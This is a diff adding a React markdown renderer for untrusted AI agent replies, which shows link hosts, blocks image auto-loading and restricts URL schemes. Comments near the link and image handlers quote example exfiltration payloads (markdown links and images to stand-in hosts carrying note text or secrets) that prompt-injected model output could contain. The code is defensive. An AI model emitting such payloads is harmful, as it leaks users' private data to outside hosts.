@@ -1,0 +1,147 @@
+import React from 'react';
+import ReactMarkdown, { defaultUrlTransform, type Components } from 'react-markdown';
+import remarkGfm from 'remark-gfm';
+import { hostOf, isObsidianOpenUri } from './links.ts';
+import { DataTable, type Column } from '../data/DataTable.tsx';
+
+/*
+ * Agent replies are untrusted model output. react-markdown does NOT render raw HTML by
+ * default (it is escaped/dropped); we deliberately do not add rehype-raw. Links are
+ * restricted to http(s)/mailto by the default URL transform and always open in a new tab
+ * with rel="noopener noreferrer".
+ */
+
+interface HastNode {
+  type: string;
+  tagName?: string;
+  value?: string;
+  properties?: Record<string, unknown>;
+  children?: HastNode[];
+}
+
+const hastText = (n: HastNode): string =>
+  n.type === 'text' ? (n.value ?? '') : (n.children ?? []).map(hastText).join('');
+
+const elements = (n: HastNode | undefined, tag: string): HastNode[] =>
+  (n?.children ?? []).filter((c) => c.type === 'element' && c.tagName === tag);
+
+/** Convert a hast <table> into DataTable props (plain-text cells). */
+function tableProps(table: HastNode): { columns: Column[]; rows: Record<string, string>[] } {
+  const head = elements(elements(table, 'thead')[0], 'tr')[0];
+  const ths = elements(head, 'th');
+  const columns: Column[] = ths.map((th, i) => ({
+    key: `c${i}`,
+    label: hastText(th).trim(),
+    align: th.properties?.align === 'right' ? 'right' : 'left',
+  }));
+  const rows = elements(elements(table, 'tbody')[0], 'tr').map((tr) =>
+    Object.fromEntries(elements(tr, 'td').map((td, i) => [`c${i}`, hastText(td).trim()])),
+  );
+  return { columns, rows };
+}
+
+const components: Components = {
+  p: ({ children }) => (
+    <p className="m-0 text-body leading-[1.65] text-text-body [text-wrap:pretty]">{children}</p>
+  ),
+  h1: ({ children }) => (
+    <h3 className="m-0 mt-[6px] text-[17px] leading-[1.3] font-bold text-fg-1">{children}</h3>
+  ),
+  h2: ({ children }) => (
+    <h3 className="m-0 mt-[6px] text-[15px] leading-[1.3] font-bold tracking-[-0.005em] text-fg-1">
+      {children}
+    </h3>
+  ),
+  h3: ({ children }) => (
+    <h4 className="m-0 mt-[4px] text-[14px] leading-[1.3] font-bold text-fg-1">{children}</h4>
+  ),
+  h4: ({ children }) => (
+    <h5 className="m-0 text-[13.5px] leading-[1.3] font-semibold text-fg-1">{children}</h5>
+  ),
+  strong: ({ children }) => <strong className="font-semibold text-fg-1">{children}</strong>,
+  ul: ({ children }) => <ul className="m-0 pl-5 flex flex-col gap-2 list-disc text-text-body">{children}</ul>,
+  ol: ({ children }) => (
+    <ol className="m-0 pl-5 flex flex-col gap-2 list-decimal text-text-body">{children}</ol>
+  ),
+  li: ({ children }) => <li className="text-body leading-[1.65] [text-wrap:pretty]">{children}</li>,
+  blockquote: ({ children }) => (
+    <blockquote className="m-0 pl-3 border-l-2 border-border text-text-muted">{children}</blockquote>
+  ),
+  hr: () => <hr className="w-full border-0 border-t border-rule m-0" />,
+  // Link text can hide the target (`[docs](https://evil/?d=<note text>)`), so external links
+  // always show their host after the text: an injected exfil URL is visible before the click.
+  a: ({ href, children }) => {
+    if (isObsidianOpenUri(href)) {
+      // Vault note link: opens the local Obsidian app, so no new tab and no host badge.
+      return (
+        <a href={href} className="text-accent-text underline underline-offset-2">
+          {children}
+        </a>
+      );
+    }
+    const host = hostOf(href);
+    return (
+      <>
+        <a
+          href={href}
+          target="_blank"
+          rel="noopener noreferrer"
+          className="text-accent-text underline underline-offset-2"
+        >
+          {children}
+        </a>
+        {host && <span className="ml-1 text-[11px] text-text-muted">↗ {host}</span>}
+      </>
+    );
+  },
+  // Never auto-load images from model output: a prompt-injected `![](https://x/?d=<secret>)`
+  // would exfiltrate data via the request with zero clicks. Show an explicit link instead.
+  img: ({ src, alt }) =>
+    typeof src === 'string' && src ? (
+      <a
+        href={src}
+        target="_blank"
+        rel="noopener noreferrer"
+        className="text-accent-text underline underline-offset-2"
+      >
+        {alt?.trim() || 'Image'} (external image{hostOf(src) ? `, ${hostOf(src)}` : ''})
+      </a>
+    ) : null,
+  // Fenced blocks arrive as <pre><code>; inline code has no <pre> parent.
+  pre: ({ children }) => (
+    <pre className="m-0 px-3 py-[10px] bg-surface-code border border-rule rounded-md font-mono text-[12px] leading-[1.6] text-fg-3 whitespace-pre overflow-auto">
+      {children}
+    </pre>
+  ),
+  code: ({ className, children }) =>
+    className?.startsWith('language-') ? (
+      <code className={className}>{children}</code>
+    ) : (
+      <code className="px-[5px] py-[1px] rounded-xs bg-surface-active font-mono text-[12.5px] text-fg-2">
+        {children}
+      </code>
+    ),
+  table: ({ node }) => {
+    const { columns, rows } = tableProps(node as unknown as HastNode);
+    return <DataTable columns={columns} rows={rows} />;
+  },
+};
+
+// The default transform strips every non-http(s)/mailto scheme. Re-allow exactly one extra
+// shape (obsidian://open with vault+file params); javascript:, data:, obsidian://new etc. stay dropped.
+const urlTransform = (url: string): string =>
+  isObsidianOpenUri(url) ? url : defaultUrlTransform(url);
+
+export const Markdown = React.memo(function Markdown({ children }: { children: string }) {
+  return (
+    <div className="flex flex-col gap-[14px]">
+      <ReactMarkdown
+        remarkPlugins={[remarkGfm]}
+        components={components}
+        urlTransform={urlTransform}
+      >
+        {children}
+      </ReactMarkdown>
+    </div>
+  );
+});
